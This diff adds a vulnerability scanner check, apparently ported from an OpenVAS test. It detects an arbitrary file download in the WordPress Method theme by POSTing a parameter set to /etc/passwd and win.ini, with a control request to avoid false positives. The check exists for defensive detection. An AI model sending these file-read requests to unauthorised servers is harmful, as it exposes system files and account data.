@@ -1,0 +1,132 @@
+# WordPress "Method" theme lib/scripts/dl-skin.php arbitrary file download (no CVE)
+#
+# lib/scripts/dl-skin.php sends the file named by the _mysite_download_skin POST parameter without restricting it
+# to the skin folder, so _mysite_download_skin=/etc/passwd returns that file.
+#
+# Detection (QoD 75): the POST of the NVT for /etc/passwd (or windows/win.ini) must answer 200 with a passwd line
+# (root:...:0:0:) or the win.ini sections. Control: the same request for a file name that cannot exist must not return
+# file content, so catch-all servers are not reported. Install folders tried: web root, /wordpress, /wp and the
+# theme folder /wp-content/themes/method.
+#
+# Ported from OpenVAS/Greenbone NVT 2014/gb_wordpress_theme_method_arbitrary_file_download_06_14.nasl (GPL-2.0-only).
+# Improvement over the NVT: nonexistent-file control and the theme folder as an extra location.
+uid: f3991c4f-fa08-43e4-be63-74c92062b21a
+name: "WordPress Method theme dl-skin.php arbitrary file download"
+description: |
+  The Method theme for WordPress sends the file named in the _mysite_download_skin parameter of
+  lib/scripts/dl-skin.php without restricting it to the skin folder, which lets anyone download local files.
+
+  This check posts _mysite_download_skin set to /etc/passwd and to windows/win.ini to lib/scripts/dl-skin.php under
+  the web root, /wordpress, /wp and /wp-content/themes/method, and reports the theme when the reply holds a passwd
+  line or the win.ini sections. The same request for a file that cannot exist must not return file content, so
+  catch-all servers are not reported. The file content is not included in the finding.
+cves: []
+severity: high
+category: file-read
+confidence_base: 0.30
+tags: [wordpress, theme, method, file-download, lfi]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+
+steps:
+  - id: gen
+    action: script
+    code: |
+      #{ ctl: "noctis" + rand_hex(6) }
+    store_as: g
+
+  - id: init-r
+    action: set_var
+    var_name: r
+    var_value: {status: 0, body: ""}
+
+  - id: init-w
+    action: set_var
+    var_name: w
+    var_value: {status: 0, body: ""}
+
+  - id: init-ctl
+    action: set_var
+    var_name: ctl
+    var_value: {status: 0, body: ""}
+
+  - id: probe-dir
+    action: set_var
+    var_name: dir
+    var_value: ""
+    loop:
+      var: dir
+      over: ["", "/wordpress", "/wp", "/wp-content/themes/method"]
+
+  - id: probe
+    action: http_request
+    method: POST
+    port: "{{port}}"
+    path: "{{dir}}/lib/scripts/dl-skin.php"
+    headers:
+      Content-Type: "application/x-www-form-urlencoded"
+    body: "_mysite_download_skin=/etc/passwd"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    store_as: r
+
+  - id: probe-win
+    action: http_request
+    method: POST
+    port: "{{port}}"
+    path: "{{dir}}/lib/scripts/dl-skin.php"
+    headers:
+      Content-Type: "application/x-www-form-urlencoded"
+    body: "_mysite_download_skin=/windows/win.ini"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    store_as: w
+
+  - id: gate
+    action: script
+    code: |
+      let b = if type_of(r.body) == "string" { r.body } else { "" };
+      let wb = if type_of(w.body) == "string" { w.body } else { "" };
+      let pw = r.status == 200 && ereg("root:.*:0:0:", b);
+      let wi = w.status == 200 && ereg("\\[(fonts|extensions|mci extensions)\\]", tolower(wb));
+      #{ ok: pw || wi }
+    store_as: m
+
+  - id: control
+    action: http_request
+    method: POST
+    port: "{{port}}"
+    condition: "m.ok"
+    path: "{{dir}}/lib/scripts/dl-skin.php"
+    headers:
+      Content-Type: "application/x-www-form-urlencoded"
+    body: "_mysite_download_skin=/{{g.ctl}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    store_as: ctl
+
+  - id: verdict
+    action: script
+    code: |
+      let b = if type_of(ctl.body) == "string" { ctl.body } else { "" };
+      #{ ok: m.ok && ctl.status > 0 && !ereg("root:.*:0:0:", b) && !ereg("\\[(fonts|extensions|mci extensions)\\]", tolower(b)) }
+    store_as: v
+
+  - id: report
+    action: match
+    source: v.ok
+    pattern: "^true$"
+    condition: "v.ok"
+    on_match:
+      finding:
+        title: "WordPress Method theme dl-skin.php arbitrary file download"
+        description: "The _mysite_download_skin parameter of the Method theme dl-skin.php returned a local system file (passwd line or win.ini sections), while the same request for a file that does not exist did not."
+        remediation: "Remove or update the Method theme, or delete lib/scripts/dl-skin.php, and review the server for other exposed files."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "POST {{dir}}/lib/scripts/dl-skin.php with _mysite_download_skin=/etc/passwd returned a system file"
+      stop: true
